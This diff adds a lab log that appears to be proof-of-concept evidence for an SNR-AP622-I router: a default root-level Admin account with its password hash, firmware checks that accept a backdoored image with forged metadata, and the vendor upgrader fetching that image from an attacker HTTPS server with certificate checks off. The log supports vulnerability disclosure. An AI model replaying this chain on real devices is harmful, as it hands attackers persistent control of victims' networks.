@@ -1,0 +1,80 @@
+[lab] observer started:  / 6.1.0-50-arm64
+eth0      Link encap:Ethernet  HWaddr 52:54:00:15:13:01  
+          inet addr:10.0.2.15  Bcast:10.0.2.255  Mask:255.255.255.0
+tmpfs                   500912         0    500912   0% /data
+### A. factory-default account state in the running system
+$ cat /etc/passwd | grep '^Admin'
+Admin:x:0:0:root:/root:/usr/bin/login_wrapper
+$ cat /etc/shadow | grep '^Admin'
+Admin:$1$K0mgkcxh$.JK3OpPEb0sL94JHUvAry1:0:0:99999:7:::
+$ grep -E 'PasswordAuth' /etc/config/dropbear
+	option PasswordAuth '1'
+	option RootPasswordAuth '1'
+$ ls -l /etc/rc.d/ | grep dropbear
+lrwxrwxrwx    1 Admin    root            18 Dec  2 17:01 K50dropbear -> ../init.d/dropbear
+lrwxrwxrwx    1 Admin    root            18 Dec  2 17:01 S19dropbear -> ../init.d/dropbear
+$ ps w | grep -E 'dropbear|nginx|uwsgi' | grep -v grep
+  585 Admin     4324 S    /usr/sbin/uwsgi --ini /etc/uwsgi/emperor.ini
+ 1140 Admin     2640 S    /usr/sbin/dropbear -F -P /var/run/dropbear.1.pid -p 22 -I 600 -K 300 -T 3
+$ netstat -lnt | grep -E ':(22|80|443) '
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      
+tcp        0      0 :::22                   :::*                    LISTEN      
+### B. vendor image check (sbin/sysupgrade -> platform_check_image + fwtool_check_image)
+$ md5sum /lab/orig.bin
+ba543ddf8f03140d0c07bf5186c311f4  /lab/orig.bin
+$ md5sum /lab/evil.bin
+c54716fff3a44580ef2725c87474cff3  /lab/evil.bin
+$ md5sum /lab/ctrl_otherboard.bin
+dc330fd36e659f69fb5cab87ca38e3a8  /lab/ctrl_otherboard.bin
+$ tar xf /lab/orig.bin -O sysupgrade-snr-ap622-i/root | md5sum
+f078aaa1aff98db7dc848d47f25b5154  -
+$ tar xf /lab/evil.bin -O sysupgrade-snr-ap622-i/root | md5sum   # root member replaced (backdoored SquashFS)
+c9bbcfd5746c1b90adf8a3cb62744dd8  -
+$ fwtool -q -i /tmp/meta.json /lab/evil.bin; cat /tmp/meta.json   # metadata forged by the attacker
+{  "supported_devices":["snr-ap622-i"], "version": { "dist": "NWS", "version": "9.9.9", "revision": "9.9.9-poc-backdoored", "board": "mediatek", "customid": "" } }
+
+$ sysupgrade -T /lab/orig.bin
+rc=0
+$ sysupgrade -T /lab/evil.bin
+rc=0
+$ sysupgrade -T /lab/ctrl_otherboard.bin
+Device snr-ap622-i not supported by this image
+Supported devices: snr-cpe-ax2
+Image check 'fwtool_check_image' failed.
+rc=1
+$ sysupgrade -F -T /lab/ctrl_otherboard.bin
+Device snr-ap622-i not supported by this image
+Supported devices: snr-cpe-ax2
+Image check 'fwtool_check_image' failed but --force given - will update anyway!
+rc=0
+[lab] ssh window open
+[lab] ssh window closed
+### C. download channel: attacker HTTPS server with an untrusted (self-signed) certificate
+$ curl --connect-timeout 4 -o /dev/null https://10.0.2.2:8443/evil.bin   # certificate verification ON
+curl: (60) Cert verify failed: BADCERT_CN_MISMATCH
+More details here: https://curl.haxx.se/docs/sslcerts.html
+
+curl failed to verify the legitimacy of the server and therefore could not
+establish a secure connection to it. To learn more about this situation and
+how to fix it, please visit the web page mentioned above.
+rc=60
+$ curl -k --connect-timeout 4 -o /dev/null https://10.0.2.2:8443/evil.bin   # vendor flag (-k, firmware.lua:22)
+rc=0
+### D. vendor CLI upgrade against the attacker URL: wlc_upgrade https://10.0.2.2:8443/evil.bin
+[lab] invoking vendor wlc_upgrade (unmodified): download -> check -> store -> install
+Downloading...
+#=#=#                                                                         ##                                                                         3.9%#####                                                                      8.2%#########                                                                 12.6%############                                                              17.0%###############                                                           21.4%##################                                                        25.7%#####################                                                     30.0%########################                                                  33.9%###########################                                               38.4%##############################                                            42.7%#################################                                         46.7%####################################                                      50.8%#######################################                                   54.9%##########################################                                59.1%#############################################                             63.3%################################################                          67.6%###################################################                       71.8%######################################################                    75.9%#########################################################                 80.2%############################################################              84.4%###############################################################           88.6%##################################################################        92.8%#####################################################################     97.2%######################################################################## 100.0%
+Check firmware...
+Init firmware...
+Model: SNR-AP622-I
+Version: 9.9.9
+Revision: 9.9.9-poc-backdoored
+Upload time: 28-12-2026 20:53:16
+Size: 14.9 MB
+Store firmware...
+.
+Install firmware...
+Cannot save config while running from ramdisk.
+Performing system upgrade...
+Command failed: Connection failed
+Success
